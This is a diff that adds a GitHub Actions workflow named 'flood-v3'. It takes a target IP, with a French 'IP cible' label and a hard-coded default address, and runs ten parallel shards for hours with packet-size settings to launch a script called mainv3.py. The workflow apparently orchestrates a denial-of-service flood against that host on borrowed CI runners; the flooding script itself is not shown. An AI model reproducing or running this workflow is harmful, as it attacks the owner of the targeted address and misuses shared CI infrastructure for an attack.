@@ -1,0 +1,37 @@
+name: flood-v3
+
+on:
+  workflow_dispatch:
+    inputs:
+      target:
+        description: "IP cible"
+        default: "193.253.37.14"
+        required: false
+
+concurrency:
+  group: flood-v3
+  cancel-in-progress: false
+
+jobs:
+  flood:
+    runs-on: ubuntu-latest
+    timeout-minutes: 320
+    strategy:
+      fail-fast: false
+      max-parallel: 10
+      matrix:
+        shard: [0, 1, 2, 3, 4, 5, 6, 7, 8, 9]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.12"
+      - name: run
+        env:
+          TARGET: ${{ inputs.target || '193.253.37.14' }}
+          SHARD: ${{ matrix.shard }}
+          SHARDS: "10"
+          MAX_RUNTIME: "18000"
+          SIZE: "1400"
+          JUMBO: "8000"
+        run: python mainv3.py
